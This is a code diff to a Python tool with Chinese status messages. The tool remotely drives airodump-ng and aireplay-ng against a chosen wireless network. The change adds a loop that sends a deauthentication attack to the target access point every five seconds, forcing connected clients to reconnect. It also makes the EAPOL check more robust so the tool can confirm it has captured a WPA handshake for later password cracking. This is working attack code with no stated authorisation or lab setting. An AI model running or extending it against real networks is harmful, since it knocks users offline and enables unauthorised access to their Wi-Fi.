@@ -457,10 +457,10 @@ class Api:
                               message=f"锁定信道 {channel} 失败", progress="失败")
                     return
 
-                set_state("handshake", progress=f"信道 {channel} 已锁定，启动 airodump-ng 抓包...")
+                set_state("handshake", progress=f"信道 {channel} 已锁定，启动 airodump-ng 抓包 + deauth 触发握手...")
 
                 cap_prefix = f"{core.WORK_DIR}/hs/handshake"
-                core.execute_remote(f"pkill -f airodump-ng 2>/dev/null", True, timeout=10)
+                core.execute_remote("pkill -9 -f airodump-ng 2>/dev/null; pkill -9 -f aireplay-ng 2>/dev/null; sleep 1", True, timeout=10)
                 core.execute_remote(f"rm -f {cap_prefix}-*", True, timeout=10)
 
                 # airodump-ng 抓指定 BSSID 的握手包
@@ -484,31 +484,47 @@ class Api:
                               message=f"启动 airodump-ng 失败：{err or out}", progress="失败")
                     return
 
-                set_state("handshake", progress=f"抓包运行中 (PID {pid})，等待握手包...")
+                set_state("handshake", progress=f"抓包运行中 (PID {pid})，每 5 秒发 deauth 触发握手...")
 
-                # 实时检测握手包是否抓到
+                # 每 5 秒发一次 deauth 触发客户端重新握手
+                deauth_count = 0
                 start_time = __import__('time').time()
+                last_deauth = 0
                 while True:
                     if stop_flags.get("handshake"):
                         break
                     elapsed = int(__import__('time').time() - start_time)
+
+                    # 每 5 秒发一次 deauth（同步执行，等 aireplay-ng 发完）
+                    if elapsed - last_deauth >= 5:
+                        last_deauth = elapsed
+                        deauth_count += 1
+                        set_state("handshake",
+                                  progress=f"发第 {deauth_count} 次 deauth... ({elapsed}s)",
+                                  log=f"aireplay-ng -0 1 -a {bssid} {mon}")
+                        # 同步发 deauth，等它完成（timeout 8 秒）
+                        core.execute_remote(
+                            f"timeout 5 aireplay-ng -0 1 -a {bssid} {mon} 2>&1 | tail -2",
+                            True, timeout=10)
+
                     # 检查 cap 文件里有没有 EAPOL
+                    # tcpdump 可能输出多行(统计+错误)，用正则提取第一个纯数字串，避免 int() 解析 '0\n0' 之类
                     _, cap_check, _ = core.execute_remote(
-                        f"tcpdump -r {cap_prefix}-01.cap 2>/dev/null | grep -c EAPOL || echo 0", timeout=10)
-                    eapol_count = (cap_check or "0").strip()
+                        f"tcpdump -r {cap_prefix}-01.cap 2>/dev/null | grep -c EAPOL || true", timeout=10)
+                    m = __import__('re').search(r'\d+', cap_check or "")
+                    eapol_count = int(m.group()) if m else 0
                     _, log_tail, _ = core.execute_remote(f"tail -3 {log_file} 2>/dev/null", timeout=5)
 
-                    if eapol_count and int(eapol_count) > 0:
+                    if eapol_count > 0:
                         set_state("handshake",
-                                  progress=f"已抓到 {eapol_count} 个 EAPOL 握手包！({elapsed}s)",
+                                  progress=f"已抓到 {eapol_count} 个 EAPOL 握手包！({elapsed}s, deauth {deauth_count} 次)",
                                   log=(log_tail or "")[-500:])
-                        # 抓到了，再 deauth 一下确保完整
                         break
 
                     set_state("handshake",
-                              progress=f"等待握手包... ({elapsed}s) EAPOL: {eapol_count}",
+                              progress=f"等待握手包... ({elapsed}s) deauth {deauth_count} 次 EAPOL: {eapol_count}",
                               log=(log_tail or "")[-500:])
-                    __import__('time').sleep(3)
+                    __import__('time').sleep(2)
 
                 # 停止抓包
                 core.execute_remote(f"kill {pid} 2>/dev/null; pkill -f airodump-ng 2>/dev/null", True, timeout=10)
